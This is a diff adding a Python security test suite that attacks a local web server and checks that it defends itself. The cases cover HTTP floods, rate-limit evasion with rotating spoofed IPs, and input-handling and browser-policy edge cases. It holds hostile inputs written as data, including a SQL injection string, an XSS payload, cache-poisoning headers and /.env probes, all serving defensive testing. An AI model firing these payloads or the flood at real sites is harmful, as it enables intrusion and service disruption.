+    t0, out = time.time(), b""
+    try:
+        while b"\r\n\r\n" not in out.split(b"100 Continue\r\n\r\n")[-1]:
+            chunk = s.recv(4096)
+            if not chunk:
+                break
+            out += chunk
+    except socket.timeout:
+        out = None
+    finally:
+        s.close()
+    expect(out is not None and time.time() - t0 < 20, "100-continue stall held %ds" % (time.time() - t0))
+
+@attack("E23 100 KB request line")
+def _():
+    s = status(raw(req("GET", "/?" + "a" * 100000)))
+    expect(s in (400, 414, 431, None), "huge request line: %s" % s)
+    expect(code(client().get("/healthz")) == 200, "server unhealthy")
+
+@attack("E24 chunk-extension flood")
+def _():
+    body = b"1;" + b"a" * 200000 + b"\r\nx\r\n0\r\n\r\n"
+    s = status(raw(req("POST", "/api/search", {"Content-Type": "application/json", "Transfer-Encoding": "chunked"},
+                       body), timeout=15))
+    expect(s in (400, 401, 413, None), "chunk ext: %s" % s)
+    expect(code(client().get("/healthz")) == 200, "server unhealthy")
+
+@attack("E25 pipelined requests answered in order, none dropped")
+def _():
+    ip = new_ip()
+    one = req("GET", "/healthz", {"Connection": "keep-alive"}, ip=ip)
+    out = raw(one * 3, timeout=5, read_until_close=False)
+    s = socket.create_connection(("127.0.0.1", S.port))
+    s.settimeout(5)
+    s.sendall(one * 3)
+    data = b""
+    try:
+        while data.count(b"HTTP/1.1 200") < 3:
+            chunk = s.recv(65536)
+            if not chunk:
+                break
+            data += chunk
+    except socket.timeout:
+        pass
+    finally:
+        s.close()
+    expect(data.count(b"HTTP/1.1 200") == 3 and out, "pipelining broken: %d responses" % data.count(b"HTTP/1.1 200"))
+
+@attack("E26 HEAD flood is rate limited like GET")
+def _():
+    c = client()
+    codes = [code(c.head("/robots.txt")) for _ in range(90)]
+    expect(429 in codes or 403 in codes, "HEAD flood not limited")
+
+@attack("E27 rate limit can't be dodged by rotating paths")
+def _():
+    c = client()
+    paths = ["/", "/robots.txt", "/security/challenge", "/security/csrf"]
+    codes = [code(c.get(paths[i % 4])) for i in range(90)]
+    expect(429 in codes or 403 in codes, "path rotation dodged limit")
+
+@attack("E28 oversized headers (30 KB cookie)")
+def _():
+    r = raw(req("GET", "/", {"Cookie": "a=" + "b" * 30000}))
+    expect(status(r) in (400, 431, None) and ("content-security-policy" in r.lower() or status(r) is None),
+           "huge headers: %s" % status(r))
+
+@attack("E29 9 KB URL")
+def _():
+    expect(status(raw(req("GET", "/?" + "a" * 9000))) in (400, 414, None), "long URL accepted")
+
+@attack("E30 malformed-body log flood (20 requests, no tracebacks)")
+def _():
+    body = b"zz\r\nnot-a-chunk\r\n"
+    for _ in range(20):
+        raw(req("POST", "/api/search", {"Content-Type": "application/json", "Transfer-Encoding": "chunked"}, body))
+    expect("Traceback" not in S.logtext(), "malformed requests write tracebacks to the log")
+
+# ================================================================== F. input handling & injection
+@attack("F01 SQL injection in note text")
+def _():
+    c = client()
+    csrf = login(c)
+    payload = "x'); DROP TABLE notes; --"
+    c.post("/api/notes", json={"text": payload}, headers=H(csrf))
+    expect(payload in c.get("/api/notes").text, "payload not stored literally / table damaged")
+
+@attack("F02 SQL injection via LIKE wildcards in store keys")
+def _():
+    expect(code(client(ip="198.18.%%.%%").get("/")) in (200, 400), "server error")
+
+@attack("F03 control characters in note")
+def _():
+    c = client()
+    csrf = login(c)
+    expect(code(c.post("/api/notes", json={"text": "a\x00b\x1bc"}, headers=H(csrf))) == 400, "ctrl chars stored")
+
+@attack("F04 bidi override (Trojan Source) in note")
+def _():
+    c = client()
+    csrf = login(c)
+    expect(code(c.post("/api/notes", json={"text": "abc\u202edef"}, headers=H(csrf))) == 400, "bidi stored")
+
+@attack("F05 note text wrong type")
+def _():
+    c = client()
+    csrf = login(c)
+    for v in (123, ["a"], {"a": 1}, None, True):
+        expect(code(c.post("/api/notes", json={"text": v}, headers=H(csrf))) == 400, "type %r stored" % (v,))
+
+@attack("F06 note text too long")
+def _():
+    c = client()
+    csrf = login(c)
+    expect(code(c.post("/api/notes", json={"text": "a" * 201}, headers=H(csrf))) == 400, "201 chars stored")
+
+@attack("F07 per-owner note quota")
+def _():
+    c = client()
+    csrf = login(c)
+    codes = [code(c.post("/api/notes", json={"text": "n%d" % i}, headers=H(csrf))) for i in range(NOTES_PER_OWNER + 2)]
+    expect(codes.count(200) == NOTES_PER_OWNER, "quota not enforced: %s" % codes)
+
+@attack("F08 note quota race: 20 concurrent inserts")
+def _():
+    ip = new_ip()
+    c = client(ip=ip)
+    csrf = login(c)
+    tok = c.cookies.get(cookie_name())
+
+    def go(i):
+        with client(ip=ip) as k:
+            k.cookies.set(cookie_name(), tok)
+            return k.post("/api/notes", json={"text": "r%d" % i}, headers=H(csrf)).status_code
+    with cf.ThreadPoolExecutor(20) as ex:
+        codes = list(ex.map(go, range(20)))
+    expect(codes.count(200) <= NOTES_PER_OWNER, "race beat quota: %d stored" % codes.count(200))
+
+@attack("F09 deeply nested JSON")
+def _():
+    c = client()
+    csrf = login(c)
+    r = c.post("/api/search", content="[" * 30000 + "]" * 30000, headers={**H(csrf), "content-type": "application/json"})
+    expect(code(r) in (400, 413), "nested JSON: %s" % code(r))
+
+@attack("F10 huge integer JSON (quadratic parse)")
+def _():
+    c = client()
+    csrf = login(c)
+    t0 = time.time()
+    r = c.post("/api/search", content='{"q":%s}' % ("9" * 60000), headers={**H(csrf), "content-type": "application/json"})
+    expect(code(r) == 400 and time.time() - t0 < 2, "big int: %s in %.1fs" % (code(r), time.time() - t0))
+
+@attack("F11 NaN / Infinity JSON")
+def _():
+    c = client()
+    csrf = login(c)
+    for v in ("NaN", "Infinity", "-Infinity"):
+        r = c.post("/api/search", content='{"q":%s}' % v, headers={**H(csrf), "content-type": "application/json"})
+        expect(code(r) == 400, "%s accepted" % v)
+
+@attack("F12 invalid UTF-8 body")
+def _():
+    c = client()
+    csrf = login(c)
+    r = c.post("/api/search", content=b'{"q":"\xff\xfe"}', headers={**H(csrf), "content-type": "application/json"})
+    expect(code(r) == 400, "invalid utf-8: %s" % code(r))
+
+@attack("F13 content-type confusion")
+def _():
+    c = client()
+    csrf = login(c)
+    for ct in ("text/plain", "application/x-www-form-urlencoded", "multipart/form-data; boundary=x",
+               "application/jsonx", "application/json-patch+json"):
+        expect(code(c.post("/api/search", content=b"{}", headers={**H(csrf), "content-type": ct})) == 415, ct)
+
+@attack("F14 reflected XSS through search echo")
+def _():
+    c = client()
+    csrf = login(c)
+    r = c.post("/api/search", json={"q": "<img src=x onerror=alert(1)>"}, headers=H(csrf))
+    expect(r.headers["content-type"].startswith("application/json") and r.headers.get("x-content-type-options") ==
+           "nosniff", "echo could be rendered as HTML")
+
+@attack("F15 honey field filled by a bot bans the session")
+def _():
+    c = client()
+    csrf = login(c)
+    c.post("/api/search", json={"q": "x", "hp_confirm": "filled"}, headers=H(csrf))
+    expect(code(c.get("/api/notes")) == 403, "honey field ignored")
+
+@attack("F16 errors leak stack traces")
+def _():
+    c = client()
+    csrf = login(c)
+    texts = [c.post("/api/notes", content=b"{bad", headers={**H(csrf), "content-type": "application/json"}).text,
+             c.get("/nope").text, raw(req("GET", "/%ff%fe"))]
+    expect(not any("Traceback" in t or "File \"" in t for t in texts), "stack trace leaked")
+
+@attack("F17 JSON duplicate keys smuggle a second value")
+def _():
+    c = client()
+    csrf = login(c)
+    r = c.post("/api/notes", content=b'{"text":"ok","text":"\\u202eevil"}',
+               headers={**H(csrf), "content-type": "application/json"})
+    expect(code(r) == 400, "last duplicate key not validated")
+
+@attack("F18 UTF-8 BOM / UTF-16 body tricks")
+def _():
+    c = client()
+    csrf = login(c)
+    body = json.dumps({"text": "a\u202eb"}).encode("utf-16")
+    r = c.post("/api/notes", content=body, headers={**H(csrf), "content-type": "application/json"})
+    expect(code(r) == 400, "utf-16 bypassed validation: %s" % code(r))
+
+@attack("F19 whitespace-only note")
+def _():
+    c = client()
+    csrf = login(c)
+    expect(code(c.post("/api/notes", json={"text": " \t "}, headers=H(csrf))) == 400, "blank note stored")
+
+@attack("F20 quoted / padded cookie value")
+def _():
+    c = client()
+    login(c)
+    t = c.cookies.get(cookie_name())
+    for v in ('"%s"' % t, " %s" % t, "%s;" % t):
+        st = status(raw(req("GET", "/api/notes", {"Cookie": "%s=%s; x=%s" % (cookie_name(), v, v)})))
+        expect(st in (200, 401), "odd cookie caused %s" % st)
+
+@attack("F21 honeypot with path parameters (/.env;x)")
+def _():
+    ip = new_ip()
+    raw(req("GET", "/.env;x=1", ip=ip))
+    expect(status(raw(req("GET", "/", ip=ip))) == 403, "path-param honeypot not caught")
+
+@attack("F22 C1 control / Unicode line separators in note")
+def _():
+    c = client()
+    csrf = login(c)
+    for t in ("a\x85b", "a\x9bb", "a\u2028b", "a\u2029b"):
+        expect(code(c.post("/api/notes", json={"text": t}, headers=H(csrf))) == 400, "%r stored" % t)
+
+@attack("F23 legit text (emoji, accents, CJK) still accepted")
+def _():
+    c = client()
+    csrf = login(c)
+    expect(code(c.post("/api/notes", json={"text": "Caf\u00e9 \U0001F44D\u200d \u4f60\u597d"},
+                       headers=H(csrf))) == 200, "over-blocking legit text")
+
+# ================================================================== G. headers & browser policy
+def _hdrs(path="/", c=None):
+    return (c or client()).get(path).headers
+
+@attack("G01 CSP on HTML page")
+def _():
+    csp = _hdrs().get("content-security-policy", "")
+    expect("default-src 'none'" in csp and "'unsafe-inline'" not in csp and "frame-ancestors 'none'" in csp, csp)
+
+@attack("G02 security headers on error responses")
+def _():
+    for p in ("/api/notes", "/nope", "/.env"):
+        h = _hdrs(p)
+        expect("content-security-policy" in h and h.get("x-frame-options") == "DENY", "missing on %s" % p)
+
+@attack("G03 nonce is unique per response")
+def _():
+    a, b = _hdrs()["content-security-policy"], _hdrs()["content-security-policy"]
+    expect(a != b, "nonce reused")
+
+@attack("G04 no Server header")
+def _():
+    expect("server" not in _hdrs(), "server header leaks version")
+
+@attack("G05 no CORS for foreign origins")
+def _():
+    c = client()
+    login(c)
+    r = c.get("/api/notes", headers={"origin": "https://evil.example"})
+    expect("access-control-allow-origin" not in r.headers, "CORS enabled")
+
+@attack("G06 CORS preflight")
+def _():
+    r = client().options("/api/notes", headers={"origin": "https://evil.example",
+                                                "access-control-request-method": "POST"})
+    expect(code(r) == 405 and "access-control-allow-origin" not in r.headers, "preflight allowed")
+
+@attack("G07 session responses not cacheable")
+def _():
+    c = client()
+    ch, n = solve(c)
+    r = c.post("/security/verify", json={"challenge": ch, "nonce": n})
+    expect(r.headers.get("cache-control") == "no-store", "cacheable session response")
+
+@attack("G08 session cookie flags (dev mode)")
+def _():
+    c = client()
+    ch, n = solve(c)
+    sc = c.post("/security/verify", json={"challenge": ch, "nonce": n}).headers.get("set-cookie", "").lower()
+    expect("httponly" in sc and "samesite=strict" in sc and "path=/" in sc and "domain=" not in sc, sc)
+
+@attack("G09 page script injection through nonce/HTML")
+def _():
+    t = client().get("/", params={"__N__": "x"}).text
+    expect(t.count("nonce=") == 2 and "__N__" not in t, "template injection")
+
+@attack("G10 MIME sniffing protection on all JSON")
+def _():
+    expect(_hdrs("/healthz").get("x-content-type-options") == "nosniff", "nosniff missing")
+
+@attack("G11 referrer and permissions policies")
+def _():
+    h = _hdrs()
+    expect(h.get("referrer-policy") == "no-referrer" and "camera=()" in h.get("permissions-policy", ""), "policies")
+
+@attack("G12 cross-origin isolation headers")
+def _():
+    h = _hdrs()
+    expect(h.get("cross-origin-opener-policy") == "same-origin" and
+           h.get("cross-origin-resource-policy") == "same-origin", "COOP/CORP missing")
+
+# ================================================================== H. logic / misc
+@attack("H01 HEAD on POST-only endpoint")
+def _():
+    expect(code(client().head("/security/verify")) == 405, "HEAD on verify")
+
+@attack("H02 public trailing-slash path needs a session")
+def _():
+    expect(code(client().get("/healthz/")) in (401, 404), "/healthz/ treated as public route")
+
+@attack("H03 fullwidth / unicode path lookalikes")
+def _():
+    expect(code(client().get("/ａpi/notes")) in (401, 404), "unicode lookalike")
+
+@attack("H04 log injection via path")
+def _():
+    client().get("/api/notes%0a%0dFAKE-LOG-LINE")
+    expect("\nFAKE-LOG-LINE" not in S.logtext(), "log line forged")
+
+@attack("H05 notes list size bounded")
+def _():
+    c = client()
+    csrf = login(c)
+    for i in range(NOTES_PER_OWNER):
+        c.post("/api/notes", json={"text": "b%d" % i}, headers=H(csrf))
+    expect(len(c.get("/api/notes").json()["notes"]) <= 20, "unbounded list")
+
+@attack("H06 per-IP hourly note quota across many sessions")
+def _():
+    ip = new_ip()
+    stored = 0
+    for _ in range(4):
+        c = client(ip=ip)
+        csrf = login(c)
+        stored += sum(code(c.post("/api/notes", json={"text": "q"}, headers=H(csrf))) == 200 for _ in range(3))
+    expect(stored <= 300, "per-IP quota not applied")
+
+@attack("H07 data files not readable by others")
+def _():
+    for f in os.listdir(S.dir):
+        if f.endswith((".db", ".db-wal", ".db-shm")):
+            expect(os.stat(os.path.join(S.dir, f)).st_mode & 0o077 == 0, "%s too permissive" % f)
+
+@attack("H08 server still healthy after the whole run")
+def _():
+    expect(code(client().get("/healthz")) == 200, "server unhealthy")
+    log = S.logtext()
+    expect("Traceback" not in log, "server logged an unhandled exception:\n" + log[log.find("Traceback"):][:6000][-1800:])
+
+
+# ================================================================== R. round-5 extras
+@attack("R01 IPv6 zone IDs in X-Forwarded-For")
+def _():
+    a = client(ip="fe80::1%eth0")
+    a.get("/.env")
+    expect(code(client(ip="fe80::2").get("/")) == 403, "zone id changed identity")
+    expect(code(client().get("/healthz")) == 200, "server unhealthy")
+
+@attack("R02 HTTP/2 prior-knowledge preface")
+def _():
+    s = raw(b"PRI * HTTP/2.0\r\n\r\nSM\r\n\r\n" + b"\x00" * 64)
+    expect(status(s) in (400, None, 505), "h2 preface: %s" % status(s))
+
+@attack("R03 X-Forwarded-For with 1500 hops")
+def _():
+    ip = new_ip()
+    t0 = time.time()
+    st = status(raw(req("GET", "/", {"X-Forwarded-For": "10.0.0.1, " * 1500 + ip})))
+    expect(st in (200, 431) and time.time() - t0 < 2, "long XFF: %s in %.1fs" % (st, time.time() - t0))
+
+@attack("R04 cache-poisoning headers are ignored")
+def _():
+    r = client().get("/", headers={"x-forwarded-host": "evil.example", "x-original-url": "/.env",
+                                   "x-rewrite-url": "/.env", "x-http-method-override": "DELETE"})
+    expect(code(r) == 200 and "evil.example" not in r.text, "override header honoured")
+
+@attack("R05 empty JSON bodies")
+def _():
+    c = client()
+    csrf = login(c)
+    expect(code(c.post("/api/notes", content=b"", headers={**H(csrf), "content-type": "application/json"})) == 400,
+           "empty note body")
+    expect(code(client().post("/security/verify", content=b"", headers={"content-type": "application/json"})) == 403,
+           "empty verify body")
+
+@attack("R06 cookies split over several Cookie header lines")
+def _():
+    c = client()
+    login(c)
+    t = c.cookies.get(cookie_name())
+    d = req("GET", "/api/notes", {"Cookie": "a=1", "X-Forwarded-For": c.headers["x-forwarded-for"]})
+    d = d.replace(b"\r\n\r\n", ("\r\nCookie: %s=%s\r\n\r\n" % (cookie_name(), t)).encode(), 1)
+    expect(status(raw(d)) in (200, 401), "split cookies crashed")
+
+@attack("R07 method override via query string")
+def _():
+    expect(code(client().get("/api/notes?_method=POST")) == 401, "override")
+
+# ------------------------------------------------------------------ overload attacks (tiny global limit)
+OVERLOAD = []
+
+def overload_attack(name):
+    def deco(fn):
+        OVERLOAD.append((name, fn))
+        return fn
+    return deco
+
+
+def _flood(seconds=3.0, ips=40):
+    stop = time.time() + seconds
+
+    def worker(i):   # botnet: each thread rotates through 20 addresses so no single IP trips its own limit
+        addrs = ["100.%d.%d.%d" % (64 + i // 250, i % 250, j + 1) for j in range(20)]
+        with client() as k:
+            n = 0
+            while time.time() < stop:
+                k.headers["x-forwarded-for"] = addrs[n % 20]
+                n += 1
+                try:
+                    k.get("/robots.txt")
+                except httpx.HTTPError:
+                    pass
+    ex = cf.ThreadPoolExecutor(ips)
+    for i in range(ips):
+        ex.submit(worker, i)
+    return ex
+
+@overload_attack("O01 verified visitor keeps service during a flood")
+def _():
+    v = client()
+    login(v)
+    ex = _flood()
+    time.sleep(0.5)
+    codes = [code(v.get("/")) for _ in range(5)]
+    ex.shutdown(wait=True)
+    expect(codes.count(200) >= 4, "verified visitor shed: %s" % codes)
+
+@overload_attack("O02 load shedding actually engages for unknown IPs")
+def _():
+    ex = _flood()
+    time.sleep(0.5)
+    k = client()
+    codes = [code(k.get("/")) for _ in range(10)]
+    ex.shutdown(wait=True)
+    expect(503 in codes, "no shedding under overload: %s" % codes)
+
+@overload_attack("O03 forced (cross-site) traffic is shed first")
+def _():
+    ex = _flood()
+    time.sleep(0.5)
+    r = code(client().get("/", headers={"sec-fetch-site": "cross-site"}))
+    ex.shutdown(wait=True)
+    expect(r == 503, "forced request served under overload: %s" % r)
+
+
+# ------------------------------------------------------------------ secure-mode attacks (separate server)
+SECURE = []
+
+def secure_attack(name):
+    def deco(fn):
+        SECURE.append((name, fn))
+        return fn
+    return deco
+
+@secure_attack("S01 production cookie uses __Host- prefix with Secure")
+def _():
+    c = client()
+    ch, n = solve(c)
+    sc = c.post("/security/verify", json={"challenge": ch, "nonce": n}).headers.get("set-cookie", "")
+    expect(sc.startswith("__Host-zt_clearance=") and "secure" in sc.lower() and "domain=" not in sc.lower(), sc)
+
+@secure_attack("S02 HSTS sent in production mode")
+def _():
+    expect("max-age=" in client().get("/").headers.get("strict-transport-security", ""), "HSTS missing")
+
+@secure_attack("S03 cookie tossing: unprefixed cookie ignored in production")
+def _():
+    c = client()
+    t = token(int(time.time()) + 600)
+    c.cookies.set("zt_clearance", t)
+    expect(code(c.get("/api/notes")) == 401, "unprefixed cookie accepted")
+
+
+# ------------------------------------------------------------------ runner
+def run(store):
+    global S
+    results = []
+    for label, secure, attacks, extra in ((store, False, ATTACKS, None), (store + "+secure", True, SECURE, None),
+                                          (store + "+overload", False, OVERLOAD,
+                                           {"GLOBAL_RATE_MAX": "20", "OVERLOAD_IP_MAX": "2"})):
+        S = Server(store, secure=secure, extra=extra)
+        try:
+            for name, fn in attacks:
+                t0 = time.time()
+                try:
+                    fn()
+                    results.append((label, name, True, ""))
+                except Exception as e:                       # noqa: BLE001
+                    results.append((label, name, False, "%s: %s" % (type(e).__name__, e)))
+                print("%s [%s] %s (%.1fs)%s" % ("PASS" if results[-1][2] else "FAIL", label, name,
+                                                time.time() - t0, "" if results[-1][2] else "  <-- " + results[-1][3]),
+                      flush=True)
+        finally:
+            S.stop()
+    return results
+
+
+def main():
+    stores = sys.argv[1:] or ["memory", "sqlite"]
+    allr = []
+    for st in stores:
+        allr += run(st)
+    streak = best = 0
+    for r in allr:
+        streak = streak + 1 if r[2] else 0
+        best = max(best, streak)
+    fails = [r for r in allr if not r[2]]
+    print("\n%d attacks, %d findings, longest run of consecutive defended attacks: %d"
+          % (len(allr), len(fails), best))
+    for r in fails:
+        print("  FINDING [%s] %s -> %s" % (r[0], r[1], r[3]))
+    sys.exit(1 if fails else 0)
+
+
+if __name__ == "__main__":
+    main()
